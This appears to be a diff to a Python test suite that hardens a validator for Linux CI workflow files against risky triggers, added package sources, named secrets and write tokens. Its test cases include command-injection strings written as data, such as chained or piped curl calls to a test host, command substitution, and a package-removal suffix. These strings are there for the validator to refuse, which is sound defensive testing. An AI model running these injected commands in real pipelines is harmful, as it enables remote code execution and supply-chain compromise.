@@ -203,8 +203,8 @@ LINUX_APT_UPDATE_LINE = ['sudo', 'apt-get', 'update']
 # refuses any entry that is not a plain package name.
 LINUX_APT_LIST = ['packages=$(python tests/linux/run.py packages)']
 LINUX_APT_LIST_LINE = [*LINUX_APT_INSTALL, '$packages']
-# No option, path, address, version or other suite.
-DISTRIBUTION_PACKAGE = r'[a-z0-9][a-z0-9.+-]+'
+# No option, path, address, version, other suite, or the trailing - that removes a package.
+DISTRIBUTION_PACKAGE = r'[a-z0-9][a-z0-9.+-]*[a-z0-9.+]'
 
 
 def is_linux_workflow(name):
@@ -212,10 +212,17 @@ def is_linux_workflow(name):
     return name is not None and re.fullmatch(r'linux-[a-z-]+\.yml', name) is not None
 
 
-def linux_workflow_is_harmless(document, text):
-    """No secret is named and no token can write, for the workflow or any job."""
+def linux_workflow_is_harmless(document):
+    """No secret is named, no token can write (workflow or job), it never runs a stranger's
+    code with the repository's rights, and it trusts no package source but the runner's own."""
     import re
-    if re.search(r'\bsecrets\b', text) or document.get('permissions') != {'contents': 'read'}:
+    triggers = document.get('on', document.get(True)) or {}      # YAML reads a bare `on` as true
+    if {'pull_request_target', 'workflow_run'} & set([triggers] if isinstance(triggers, str) else triggers):
+        return False
+    if re.search(r'/etc/apt\b|add-apt-repository|apt-key|sources\.list|apt\.conf', str(document['jobs'])):
+        return False
+    named = re.search(r'\bsecrets\b', str(document))      # the parsed file, so not its comments
+    if named or document.get('permissions') != {'contents': 'read'}:
         return False
     return all(isinstance(job.get('permissions', {}), dict)
                and set(job.get('permissions', {}).values()) <= {'read'}
@@ -270,7 +277,7 @@ def test_all_release_workflow_package_execution_is_pinned_and_hash_locked():
         document = yaml.safe_load(path.read_text())
         inventories[path.name] = release_install_inventory(document, path.name)
         if is_linux_workflow(path.name):
-            assert linux_workflow_is_harmless(document, path.read_text()), path.name
+            assert linux_workflow_is_harmless(document), path.name
     assert inventories['harbor-build.yml'] and inventories['regression-gate.yml']
     linux = {tokens for _job, _step, tokens in inventories[LINUX_WORKFLOW]}
     assert linux == {('python', '-m', 'pip', 'install', *LINUX_LOCKED_PIP_ARGS), tuple(LINUX_APT_LINE),
@@ -310,6 +317,12 @@ def test_linux_workflow_may_refresh_the_package_index_once_before_its_install():
     'sudo apt-get install --no-install-recommends -y xvfb=1.0',
     'sudo apt-get install --no-install-recommends -y xvfb/noble-backports',
     'sudo apt-get install --no-install-recommends -y xvfb --allow-unauthenticated',
+    'sudo apt-get install --no-install-recommends -y xvfb ca-certificates-',
+    'sudo apt-get install --no-install-recommends -y xvfb; curl https://example.test/x',
+    'sudo apt-get install --no-install-recommends -y xvfb && curl https://example.test/x',
+    'sudo apt-get install --no-install-recommends -y xvfb | sh',
+    'sudo apt-get install --no-install-recommends -y $(curl https://example.test/x)',
+    'sudo apt-get install --no-install-recommends -y `cat list`',
     'sudo apt-get install --no-install-recommends -y $others',
     'sudo apt-get install --no-install-recommends -y $packages',
     'packages="$(curl https://example.test/list)"\nsudo apt-get install --no-install-recommends -y $packages',
@@ -340,12 +353,15 @@ def test_the_live_tests_list_is_the_one_run_py_checked():
 
 @pytest.mark.parametrize('change', [
     {'permissions': {'contents': 'write'}}, {'permissions': None}, {'jobs': {'a': {'permissions': {'actions': 'write'}}}},
+    {'on': {'pull_request_target': None}}, {True: ['push', 'workflow_run']}, {True: 'workflow_run'},
+    {'jobs': {'a': {'steps': [{'run': 'echo deb http://example.test x main > /etc/apt/sources.list.d/x.list'}]}}},
+    {'jobs': {'a': {'steps': [{'run': 'sudo add-apt-repository ppa:someone/thing'}]}}},
     {'jobs': {'a': {'permissions': 'write-all'}}}, {'jobs': {'a': {'environment': 'release'}}}])
 def test_a_linux_workflow_with_anything_to_take_is_refused(change):
     plain = {'permissions': {'contents': 'read'}, 'jobs': {'a': {'permissions': {'pull-requests': 'read'}}}}
-    assert linux_workflow_is_harmless(plain, 'env: {}')
-    assert not linux_workflow_is_harmless({**plain, **change}, 'env: {}')
-    assert not linux_workflow_is_harmless(plain, 'KEY: ${{ secrets.KEY }}')
+    assert linux_workflow_is_harmless(plain)
+    assert not linux_workflow_is_harmless({**plain, **change})
+    assert not linux_workflow_is_harmless({**plain, 'env': {'KEY': '${{ secrets.KEY }}'}})
 
 
 def test_a_linux_job_installs_distribution_packages_only_once():
